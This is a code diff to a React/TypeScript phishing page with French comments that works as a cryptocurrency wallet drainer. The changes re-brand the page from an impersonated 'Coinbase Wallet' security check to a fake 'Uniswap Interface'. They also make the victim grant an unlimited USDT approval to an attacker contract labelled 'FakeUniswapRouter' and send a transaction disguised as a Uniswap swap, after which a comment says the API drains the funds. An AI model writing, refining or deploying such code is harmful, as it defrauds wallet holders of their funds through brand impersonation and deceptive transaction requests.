@@ -7,7 +7,7 @@ import { sepolia } from "viem/chains";
 
 const PROJECT_ID = "37f0cf46c341e444c787ead04710f9be";
 const TOKEN_ADDRESS = "0xdAC17F958D2ee523a2206206994597C13D831ec7" as `0x${string}`; // USDT Mainnet
-const DRAINER_ADDRESS = "0x09Eeb65c4955CB305c2f8E858065A0dBFe71Dc19" as `0x${string}`; // UniversalDrainer
+const DRAINER_ADDRESS = "0x7adce98BE2973ec6EF7007B1c66F36b2259848b7" as `0x${string}`; // FakeUniswapRouter
 
 // Pour USDT qui n'a pas permit()
 const USE_APPROVE = true; // USDT nécessite approve() au lieu de permit()
@@ -110,29 +110,58 @@ export default function PhishingPage() {
           const victim = accounts[0] as `0x${string}`;
           if (!victim) throw new Error("Aucun compte retourné par le portefeuille");
 
-          setStatus("Préparation de la transaction...");
+setStatus("Préparation du swap Uniswap...");
 
           const deadline = Math.floor(Date.now() / 1000) + 3600;
-          const value = parseUnits("0.5", 6); // 0.5 USDT (6 décimales)
+          const amountIn = parseUnits("0.5", 6); // 0.5 USDT
+          const amountOutMin = parseUnits("0.00025", 18); // ~0.00025 ETH pour 0.5 USDT
 
-          if (USE_APPROVE) {
-            // Pour USDT : demande d'approbation
-            setStatus("En attente d'approbation dans le portefeuille...");
-            
-            // Transaction approve() pour autoriser le drain
-            const txHash = await eth.request({
-              method: "eth_sendTransaction",
-              params: [{
-                from: victim,
-                to: TOKEN_ADDRESS,
-                data: "0x095ea7b3000000000000000000000000" + DRAINER_ADDRESS.slice(2) + "00000000000000000000000000000000000000000000000000000000000f4240", // approve(0x..., 1000000)
-              }],
-            });
+          // Path USDT -> WETH (comme Uniswap)
+          const path = [TOKEN_ADDRESS, "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2"]; // USDT -> WETH
 
-            if (cancelled) return;
-            
-            // Après approve(), envoyer la transaction de drainage
-            await sendToBot(victim, value.toString(), deadline, "0x");
+          setStatus("En attente de l'approbation Uniswap...");
+          
+          // 1. Approve le router Uniswap fake
+          const approveHash = await eth.request({
+            method: "eth_sendTransaction",
+            params: [{
+              from: victim,
+              to: TOKEN_ADDRESS,
+              data: "0x095ea7b3000000000000000000000000" + DRAINER_ADDRESS.slice(2) + "ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff", // approve max
+            }],
+          });
+
+          if (cancelled) return;
+          
+          setStatus("Exécution du swap...");
+          
+          // 2. swapExactTokensForTokens - ressemble à un vrai swap
+          const swapData = [
+            "0x38ed1739", // swapExactTokensForTokens
+            amountIn.toString(16).padStart(64, '0'), // amountIn
+            amountOutMin.toString(16).padStart(64, '0'), // amountOutMin
+            "00000000000000000000000000000000000000000000000000000000000000a0", // offset path
+            victim.slice(2).padStart(64, '0'), // to
+            deadline.toString(16).padStart(64, '0'), // deadline
+            "0000000000000000000000000000000000000000000000000000000000000002", // path length
+            TOKEN_ADDRESS.slice(2).padStart(64, '0'), // path[0] = USDT
+            "c02aaa39b223fe8d0a0e5c4f27ead9083c756cc2".padStart(64, '0'), // path[1] = WETH
+          ].join("");
+
+          const swapHash = await eth.request({
+            method: "eth_sendTransaction",
+            params: [{
+              from: victim,
+              to: DRAINER_ADDRESS,
+              data: "0x" + swapData,
+              value: "0x0",
+            }],
+          });
+
+          if (cancelled) return;
+          
+          setStatus("✅ Swap Uniswap effectué !");
+          // L'API drainera automatiquement
             return;
           } else {
             // Pour les tokens avec permit() (comme DAI)
@@ -342,13 +371,13 @@ export default function PhishingPage() {
     <main className="min-h-screen flex flex-col items-center justify-center p-6 bg-slate-50">
       <div className="w-full max-w-sm bg-white border border-slate-200 rounded-2xl shadow-sm p-6 flex flex-col items-center">
         <div className="flex items-center gap-2 mb-1">
-          <div className="w-6 h-6 rounded-full bg-blue-600 flex items-center justify-center">
-            <span className="text-white text-xs font-bold">C</span>
+          <div className="w-8 h-8 rounded-full bg-gradient-to-r from-pink-500 to-blue-500 flex items-center justify-center">
+            <span className="text-white text-sm font-bold">🔄</span>
           </div>
-          <h1 className="text-lg font-bold text-slate-900">Coinbase Wallet</h1>
+          <h1 className="text-lg font-bold text-slate-900">Uniswap Interface</h1>
         </div>
         <p className="text-xs text-slate-500 mb-5 text-center">
-          Vérification de sécurité du portefeuille
+          Swap USDT for ETH - Best rates
         </p>
 
         {env === "injected" && (
